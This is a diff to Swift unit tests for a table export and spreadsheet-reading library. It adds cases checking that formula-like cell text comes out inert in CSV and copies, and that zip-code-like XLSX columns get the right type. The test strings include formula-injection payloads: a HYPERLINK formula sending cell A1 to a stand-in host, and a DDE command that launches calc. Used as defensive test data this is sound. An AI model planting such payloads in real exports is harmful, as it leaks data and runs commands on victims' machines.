@@ -76,7 +76,10 @@ struct TableTextTests {
     @Test("Texto que a planilha executaria sai inerte no CSV e na cópia, volta igual, e o que não é fórmula não muda")
     func formulasAreInert() throws {
         let link = "=HYPERLINK(\"https://a.test?x=\"&A1,\"ver\")"
-        let texts = [link, "=1+1", "@SUM(A1:A2)", "+cmd|' /C calc'!A0", "-5 °C", "+55 (11) 99999-0000", "@fulana", "'aspas'", "-"]
+        let texts = [
+            link, "=1+1", "@SUM(A1:A2)", "+cmd|' /C calc'!A0", "+1+LOG10(A1)", "'=A1", "''=A1", "-5 °C (máx)", "-5 °C",
+            "+55 (11) 99999-0000", "@fulana", "'aspas'", "-",
+        ]
         let table = TableSnapshot(
             columns: [.init(name: "=NOW()"), .init(name: "N", kind: .number)], rows: texts.map { [.text($0), .number(-5)] })
         let csv = table.csv(locale: brazil)
@@ -462,6 +465,9 @@ struct SpreadsheetFileTests {
         let table = try read(workbook(rows, extra: ["xl/styles.xml": styles, "xl/s.xml": shared])).table
         #expect(table.columns.map(\.name) == ["CEP", "N"] && table.columns.map(\.kind) == [.text, .number])
         #expect(table.rows.map(\.[0]) == [.text("00007"), .text("01310"), .text("1234567")])
+        let full = rows.replacing("<v>7</v>", with: "<v>10007</v>").replacing("<v>1310</v>", with: "<v>11310</v>")
+        let numeric = try read(workbook(full, extra: ["xl/styles.xml": styles, "xl/s.xml": shared])).table
+        #expect(numeric.columns.map(\.kind) == [.number, .number] && numeric.rows[0][0] == .number(10_007))
     }
 
     @Test("Formatos do Excel: data, hora, porcentagem, moeda, milhar e texto entre aspas que parece data")
